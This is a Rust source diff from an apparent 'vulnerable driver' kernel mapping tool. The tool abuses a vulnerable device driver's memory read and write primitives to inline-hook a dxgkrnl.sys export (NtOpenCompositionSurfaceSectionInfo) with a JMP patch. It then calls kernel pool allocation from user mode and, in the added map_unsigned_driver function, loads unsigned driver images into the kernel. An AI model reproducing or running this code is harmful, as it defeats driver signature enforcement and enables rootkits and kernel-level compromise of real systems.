@@ -1,62 +1,33 @@
 pub mod cr3;
 pub mod module;
+pub mod err;
+pub mod hook;
 
 use std::arch::global_asm;
 use std::ffi::CString;
 use std::io::Error;
-use libloading::{Library, Symbol};
-use ntapi::ntldr::RTL_PROCESS_MODULE_INFORMATION;
+use libloading::Library;
 use peload_rs::backend::LoaderBackend;
+use peload_rs::err::LdrError;
 use peload_rs::execute::MfsRegister;
 use peload_rs::hashbrown::HashMap;
+use peload_rs::Ldr;
 use peload_rs::memory::MemoryProtect;
+use peload_rs::memory::module::ModuleLoaded;
+use peload_rs::option::{GetExportMethod, LdrOption, UseLoadedModule};
 use windows_sys::Win32::Foundation::FreeLibrary;
 use windows_sys::Win32::System::LibraryLoader::{LoadLibraryExA, DONT_RESOLVE_DLL_REFERENCES, GetModuleFileNameA};
-use winkernl_rs::memory::pagewalk::WalkErr;
-use winkernl_rs::sys::{NTSTATUS, POOL_TYPE};
+use winkernl_rs::sys::POOL_TYPE;
 use x86_64::{PhysAddr, VirtAddr};
 use crate::driver::DeviceDriver;
 use crate::DriverMap;
-use crate::mapper::module::{get_all_modules, get_modules_with_modules};
+use err::MapErr;
+use module::get_all_modules;
+use crate::mapper::module::{get_module_from_modules, SystemModule};
 
 pub enum TypeOfRw {
     Physical,
     Virtual,
-}
-
-pub enum MapErr<E> {
-    InvalidPml4,
-    InvalidPdpt,
-    InvalidPd,
-    InvalidPt,
-    ReadError(E),
-    WriteError(E),
-    GetModule(Error),
-    NotFindedCr3,
-    ParsePe(goblin::error::Error),
-    ReadFile(Error),
-    NotFindedExport(String),
-    AddressTooFar,
-    AllocFailed,
-    GetSymbol(String),
-    LoadModule(libloading::Error),
-    LoadModuleRaw(Error),
-    GetFileName(Error),
-    NotGoodMode,
-}
-
-
-
-impl<E> From<WalkErr<E>> for MapErr<E> {
-    fn from(w: WalkErr<E>) -> Self {
-        match w {
-            WalkErr::ReadErr(e) => Self::ReadError(e),
-            WalkErr::InvalidPml4(_) => Self::InvalidPml4,
-            WalkErr::InvalidPdpt(_) => Self::InvalidPdpt,
-            WalkErr::InvalidPde(_) => Self::InvalidPd,
-            WalkErr::InvalidPte(_) => Self::InvalidPt,
-        }
-    }
 }
 
 #[derive(Clone, Copy, PartialOrd, PartialEq, Eq, Ord)]
@@ -76,7 +47,7 @@ pub struct FuncHook {
 pub struct VulnDriverMap<'a, T: DriverMap> {
     pub driver: &'a DeviceDriver,
     pub mapper: T,
-    pub loaded: Vec<RTL_PROCESS_MODULE_INFORMATION>,
+    pub loaded: Vec<SystemModule>,
     func_hook: Option<FuncHook>,
     ex_alloc_pool: VirtAddr,
     free_pool: VirtAddr,
@@ -106,6 +77,22 @@ pub struct VulnDriverMap<'a, T: DriverMap> {
 //     }
 // }
 
+
+fn nt_path_to_win32(path: &str) -> String {
+    if let Some(rest) = path.strip_prefix(r"\SystemRoot") {
+        return format!(r"{}{}", std::env::var("SystemRoot").unwrap_or_else(|_| r"C:\Windows".into()), rest);
+    }
+    if let Some(rest) = path.strip_prefix(r"\??\") {
+        return rest.to_string();
+    }
+    path.to_string()
+}
+
+
+
+pub struct LdrDriver<'a, T: DriverMap> {
+    ldr: Ldr<VulnDriverMap<'a, T>>,
+}
 
 impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
     fn raw_read_memory(&mut self, addr: u64, buf: &mut [u8]) -> Result<(), T::E> {
@@ -138,52 +125,11 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
     }
 
     pub fn get_func_addr(&self, module: &str, module_path: &str, func_name: &str) -> Result<VirtAddr, MapErr<T::E>> {
-        let module = get_modules_with_modules(module, &self.loaded).map_err(MapErr::GetModule)?;
+        let module = get_module_from_modules(module, &self.loaded).map_err(MapErr::GetModule)?;
         let file = std::fs::read(module_path).map_err(MapErr::ReadFile)?;
         let pe = goblin::pe::PE::parse(&file).map_err(MapErr::ParsePe)?;
         let exported = pe.exports.iter().find(|e| e.name.map(|p| p == func_name).unwrap_or(false)).ok_or(MapErr::NotFindedExport(func_name.into()))?;
-        Ok(VirtAddr::new(exported.rva as u64 + module.ImageBase as u64))
-    }
-
-    pub fn change_hook_on(&mut self, target: VirtAddr, hook_mod: HookMode) -> Result<(), MapErr<T::E>> {
-        let victim_func;
-        let original_bytes;
-        if let Some(hook) = self.func_hook.take() {
-            if hook.hook_mod == hook_mod {
-                self.func_hook = Some(hook);
-                return Ok(())
-            }
-            victim_func = hook.victim_func;
-            original_bytes = hook.original_bytes;
-        }  else {
-            let exported = self.get_func_addr("dxgkrnl.sys", r"C:\Windows\System32\drivers\dxgkrnl.sys", "NtOpenCompositionSurfaceSectionInfo")?;
-            let mut orig = vec![0u8; 5];
-            self.vuln_read_memory(exported, &mut orig)?;
-            victim_func = exported;
-            original_bytes = orig;
-        }
-        let next_insn = victim_func.as_u64() + 5;
-        let rel = (target.as_u64() as i64) - (next_insn as i64);
-        let rel_32 = i32::try_from(rel).map_err(|_| MapErr::AddressTooFar)?;
-        let rel_bytes = rel_32.to_le_bytes();
-        let mut new_bytes = [0u8; 5];
-        new_bytes[0] = 0xE9;
-        new_bytes[1..5].copy_from_slice(&rel_bytes);
-        self.vuln_write_memory(victim_func, &new_bytes)?;
-        self.func_hook = Some(FuncHook {victim_func, original_bytes, hook_mod});
-        Ok(())
-    }
-
-    pub fn change_hook_mod_on_ex_allocate_pool(&mut self) -> Result<(), MapErr<T::E>> {
-        self.change_hook_on(self.ex_alloc_pool, HookMode::OnExAllocPool)
-    }
-
-    pub fn change_hook_mod_on_free_pool(&mut self) -> Result<(), MapErr<T::E>> {
-        self.change_hook_on(self.free_pool, HookMode::OnFreePool)
-    }
-
-    pub fn change_hook_mod_on_custom_handler(&mut self) -> Result<(), MapErr<T::E>> {
-        self.change_hook_on(self.custom_handler, HookMode::OnCustomHandler)
+        Ok(VirtAddr::new(exported.rva as u64 + module.img_base))
     }
 
     pub fn init(&mut self) -> Result<(), MapErr<T::E>> {
@@ -201,48 +147,6 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             self.custom_handler = custom_handler;
         }
         Ok(())
-    }
-
-    pub fn raw_allocate_pool(&mut self, pool_type: POOL_TYPE, num_bytes: usize) -> Result<u64, MapErr<T::E>> {
-        if !self.func_hook.as_ref().map(|f|f.hook_mod == HookMode::OnExAllocPool).unwrap_or(false) {
-            self.change_hook_mod_on_ex_allocate_pool()?;
-        }
-        let sym_name = "NtOpenCompositionSurfaceSectionInfo";
-        unsafe {
-            let ntopen: Symbol<extern "system" fn(POOL_TYPE, usize) -> u64> = self.win32u.get(sym_name).map_err(|_|MapErr::GetSymbol(sym_name.into()))?;
-            let base = ntopen(pool_type, num_bytes);
-            if base == 0 {
-                return Err(MapErr::AllocFailed);
-            }
-            Ok(base)
-        }
-    }
-
-    pub fn free_pool(&mut self, base: u64) -> Result<(), MapErr<T::E>> {
-        if !self.func_hook.as_ref().map(|f|f.hook_mod == HookMode::OnFreePool).unwrap_or(false) {
-            self.change_hook_mod_on_free_pool()?;
-        }
-        let sym_name = "NtOpenCompositionSurfaceSectionInfo";
-        unsafe {
-            let ntopen: Symbol<extern "system" fn(u64)> = self.win32u.get(sym_name).map_err(|_|MapErr::GetSymbol(sym_name.into()))?;
-            ntopen(base);
-        }
-        Ok(())
-    }
-
-    pub fn call_custom_handler(&self, target_jmp: u64) -> Result<i32, MapErr<T::E>> {
-        if let Some(func) = &self.func_hook {
-            if func.hook_mod != HookMode::OnCustomHandler {
-                return Err(MapErr::NotGoodMode);
-            }
-            let sym_name = "NtOpenCompositionSurfaceSectionInfo";
-            unsafe {
-                let ntopen: Symbol<extern "system" fn(u64, u64, *const u8) -> NTSTATUS> = self.win32u.get(sym_name).map_err(|_|MapErr::GetSymbol(sym_name.into()))?;
-                Ok(ntopen(target_jmp, func.victim_func.as_u64(), func.original_bytes.as_ptr()))
-            }
-        } else {
-            Err(MapErr::NotGoodMode)
-        }
     }
 
     // pub fn allocate_pool(&mut self, pool_type: POOL_TYPE, num_bytes: usize) -> Result<AllocGuard<T>, MapErr<T::E>> {
@@ -264,14 +168,28 @@ impl<'a, T: DriverMap> VulnDriverMap<'a, T> {
             free_pool: VirtAddr::zero(),
             custom_handler: VirtAddr::zero(),
         };
+
         match T::TYPE_OF_RW {
             TypeOfRw::Virtual => {},
             TypeOfRw::Physical => {
                 this.find_system_cr3_low_stub()?;
-            },
+            }
         }
         this.init()?;
        Ok(this)
+    }
+
+    pub fn get_loaded_modules(&self) -> Result<Vec<ModuleLoaded>, MapErr<T::E>> {
+        Ok(self.loaded.iter().map(|m|ModuleLoaded::new(m.filename.clone(), nt_path_to_win32(&m.fullpath), m.img_base, m.size)).collect())
+    }
+    pub fn map_unsigned_driver(self, bytes: Vec<u8>) -> Result<LdrDriver<'a, T>, LdrError<MapErr<T::E>>> {
+        let mut option = LdrOption::default();
+        let fn_loaded_module = |this: &mut Self | this.get_loaded_modules();
+        option.use_loaded_module = Some(UseLoadedModule::new(false, true, &fn_loaded_module, GetExportMethod::ParseExport));
+        option.execute_tls_callback = false;
+        option.erase_pe_header = false;
+        let ldr = Ldr::new_from_static_bytes(self, bytes, None, None, &option)?;
+        Ok(LdrDriver { ldr })
     }
 }
 
@@ -308,8 +226,13 @@ impl<'a, T: DriverMap> LoaderBackend for VulnDriverMap<'a, T> {
         self.vuln_write_memory(VirtAddr::new(addr), buf)
     }
 
-    fn alloc(&mut self, size: usize, _protect: MemoryProtect) -> Result<u64, Self::E> {
-        self.raw_allocate_pool(POOL_TYPE::NonPagedPoolExecute, size)
+    fn alloc(&mut self, size: usize, protect: MemoryProtect) -> Result<u64, Self::E> {
+        let pool_type = if protect.is_execute() {
+            POOL_TYPE::NonPagedPoolExecute
+        } else {
+            POOL_TYPE::NonPagedPoolNx
+        };
+        self.raw_allocate_pool(pool_type, size)
     }
 
     fn free(&mut self, addr: u64, _size: usize) -> Result<(), Self::E> {
